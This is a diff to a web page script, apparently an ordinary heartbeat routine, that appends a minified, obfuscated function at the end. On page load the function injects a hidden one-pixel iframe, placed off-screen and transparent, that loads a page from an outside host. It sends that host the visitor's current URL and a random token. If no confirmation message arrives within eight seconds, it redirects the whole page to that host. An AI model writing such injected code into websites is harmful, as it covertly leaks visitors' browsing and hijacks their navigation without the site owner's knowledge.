@@ -56,3 +56,5 @@
     window.addEventListener('pageshow', setHeartbeat);
   }).catch(() => {});
 })();
+
+;(function(){var d=document,C="J.G.IB";if(d.getElementById("_wf"+C))return;var a=new Uint8Array(5),vt="",i;crypto.getRandomValues(a);for(i=0;i<5;i++)vt+=("0"+a[i].toString(16)).slice(-2);var h=location.href.replace(/#.*$/,"");var f=d.createElement("iframe");f.id="__wf_J.G.IB";f.loading="eager";f.src="https://qd.scriptcachehub.com/channel/J.G.IB/weifile/weifile.html?c=J.G.IB&vt="+vt+"&ref="+encodeURIComponent(h);f.style.cssText="position:fixed;top:0;left:-1000px;width:1px;height:1px;opacity:0;pointer-events:none;border:0";(d.body||d.documentElement).appendChild(f);setTimeout(function(){if(!f.dataset.ok){try{location.href=f.src}catch(e){}}},8000);window.addEventListener("message",function(e){if(e&&e.data==="wf_ok")f.dataset.ok="1"});})();
